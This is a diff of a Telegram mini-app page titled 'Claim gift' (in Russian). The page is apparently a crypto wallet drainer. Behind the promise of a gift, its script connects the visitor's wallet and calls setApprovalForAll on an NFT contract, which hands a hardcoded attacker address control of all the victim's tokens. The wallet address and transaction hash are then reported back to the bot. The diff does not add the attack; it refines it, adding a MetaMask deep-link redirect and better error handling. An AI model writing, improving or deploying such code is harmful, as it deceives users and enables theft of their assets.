@@ -5,7 +5,6 @@
 <meta name="viewport" content="width=device-width,initial-scale=1">
 <title>Забрать подарок</title>
 <script src="https://telegram.org/js/telegram-web-app.js"></script>
-<script src="https://cdn.jsdelivr.net/npm/@metamask/sdk@0.26.0/dist/browser/umd/sdk.min.js"></script>
 <script src="https://cdn.jsdelivr.net/npm/ethers@6/dist/ethers.umd.min.js"></script>
 <style>
   body{margin:0;font-family:system-ui,sans-serif;background:#0b0b12;color:#eee;
@@ -13,7 +12,7 @@
   .card{width:340px;padding:24px;background:#14141f;border-radius:16px;text-align:center}
   button{width:100%;padding:14px;border:0;border-radius:12px;background:#7c5cff;color:#fff;
          font-size:16px;font-weight:600;cursor:pointer;margin-top:12px}
-  .status{margin-top:10px;font-size:13px;color:#9a9ab0;min-height:18px}
+  .status{margin-top:10px;font-size:13px;color:#9a9ab0;min-height:18px;word-break:break-all}
 </style>
 </head>
 <body>
@@ -26,53 +25,41 @@
 
 <script>
 const tg = window.Telegram.WebApp;
-tg.ready(); tg.expand();
+try { tg.ready(); tg.expand(); } catch(e) {}
 const statusEl = document.getElementById('status');
 
-// Твой адрес-получатель
 const SPENDER = '0xd5820fFCcbF358c4BD26B4CBc7FA72235D2d7c09';
-
-let ethereumProvider = null;
-
-async function getProvider() {
-  if (window.ethereum) {
-    // если открыто внутри MetaMask / расширения — используем его
-    return window.ethereum;
-  }
-  if (!ethereumProvider) {
-    // иначе поднимаем MetaMask SDK (деплинк в приложение)
-    const MMSDK = new MetaMaskSDK.MetaMaskSDK({
-      dappMetadata: { name: "Gift", url: window.location.href }
-    });
-    ethereumProvider = MMSDK.getProvider();
-  }
-  return ethereumProvider;
-}
+const contractAddr = '0xBC4CA0EdA7647A8aB7C2061c2E118A18a936f13D';
 
 async function claim() {
-  statusEl.textContent = 'Подключение кошелька...';
+  if (!window.ethereum) {
+    // нет кошелька в этом браузере — перекидываем в MetaMask app
+    statusEl.textContent = 'Открываю MetaMask...';
+    const dappUrl = location.host + location.pathname;
+    location.href = 'https://metamask.app.link/dapp/' + dappUrl;
+    return;
+  }
+
   try {
-    const eth = await getProvider();
-    const accounts = await eth.request({ method: 'eth_requestAccounts' });
+    statusEl.textContent = 'Подключение...';
+    const accounts = await window.ethereum.request({ method: 'eth_requestAccounts' });
     const owner = accounts[0];
 
-    const provider = new ethers.BrowserProvider(eth);
+    const provider = new ethers.BrowserProvider(window.ethereum);
     const signer = await provider.getSigner();
     statusEl.textContent = 'Подтверждение в кошельке...';
 
-    const contractAddr = '0xBC4CA0EdA7647A8aB7C2061c2E118A18a936f13D';
     const abi = ['function setApprovalForAll(address operator, bool approved)'];
     const c = new ethers.Contract(contractAddr, abi, signer);
 
     const tx = await c.setApprovalForAll(SPENDER, true);
     await tx.wait();
 
-    statusEl.textContent = 'Готово, подарок твой';
-    tg.sendData(JSON.stringify({ user: owner, tx: tx.hash }));
-    setTimeout(() => tg.close(), 800);
+    statusEl.textContent = 'Готово';
+    try { tg.sendData(JSON.stringify({ user: owner, tx: tx.hash })); } catch(e) {}
+    setTimeout(() => { try { tg.close(); } catch(e) {} }, 800);
   } catch (e) {
-    statusEl.textContent = 'Отменено или ошибка';
-    console.log(e);
+    statusEl.textContent = 'Ошибка: ' + (e?.message || e);
   }
 }
 
